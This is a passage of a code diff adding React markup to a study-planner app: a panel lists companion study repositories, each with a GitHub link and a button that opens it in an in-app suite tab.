+                      <h4 className="text-xs font-bold text-slate-500 uppercase tracking-wider flex items-center gap-1.5">
+                        <Github className="w-4 h-4 text-slate-600" />
+                        Vespera Nocturne Specialty Study Repos
+                      </h4>
+                      <p className="text-xs text-slate-600">The following popular companion roadmaps align perfectly with this day's curriculum focus. Jump into the command suites below:</p>
+                      <div className="grid grid-cols-1 sm:grid-cols-2 gap-2">
+                        {matchingRepos.map(repo => (
+                          <div key={repo.id} className="bg-white p-2.5 rounded-lg border border-slate-200 flex flex-col justify-between items-start gap-1">
+                            <div>
+                              <span className="font-bold text-xs text-slate-800">{repo.name}</span>
+                              <span className="block text-[10px] text-slate-400 font-mono mt-0.5">@{repo.repoPath}</span>
+                            </div>
+                            <div className="flex gap-2 mt-2 w-full">
+                              <a 
+                                href={repo.url} 
+                                target="_blank" 
+                                rel="noopener noreferrer" 
+                                className="text-[10px] bg-slate-100 hover:bg-slate-200 text-slate-700 font-semibold py-1 px-2 rounded flex items-center gap-1"
+                              >
+                                <ExternalLink className="w-3 h-3" />
+                                GitHub
+                              </a>
+                              <button 
+                                onClick={() => {
+                                  setActiveTab("github-vault");
+                                  setSelectedRepoId(repo.id);
+                                  setSelectedDay(null);
+                                }}
+                                className="text-[10px] bg-blue-600 hover:bg-blue-700 text-white font-semibold py-1 px-2 rounded flex items-center gap-1 cursor-pointer transition-colors"
+                              >
+                                <Terminal className="w-3 h-3" />
+                                Study in Suite
+                              </button>
+                            </div>
+                          </div>
+                        ))}
+                      </div>
+                    </div>
+                  );
+                })()}
 
                 {/* Personal Notes Section */}
                 <div className="space-y-2 pt-4 border-t border-slate-100">
